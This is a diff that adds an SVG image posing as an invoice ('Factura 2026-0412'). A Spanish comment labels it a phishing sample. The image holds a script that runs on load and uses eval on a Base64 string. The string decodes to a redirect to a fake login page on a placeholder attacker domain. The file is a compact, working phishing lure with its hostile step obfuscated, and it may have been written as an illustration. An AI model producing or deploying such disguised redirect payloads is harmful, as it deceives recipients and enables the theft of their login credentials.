@@ -1,0 +1,8 @@
+<!-- Phishing: una factura falsa que redirige a una página de inicio de sesión falsa con código en Base64 -->
+<svg xmlns="http://www.w3.org/2000/svg" width="40" height="20" viewBox="0 0 40 20">
+<rect id="dibujo" width="40" height="20" fill="#2f5d46"/>
+<text x="2" y="12" font-size="3">Factura 2026-0412</text>
+<script><![CDATA[
+    eval(atob('d2luZG93LmxvY2F0aW9uLmhyZWYgPSAnaHR0cHM6Ly9hdGFjYW50ZS5lamVtcGxvL2xvZ2luJw=='))
+]]></script>
+</svg>
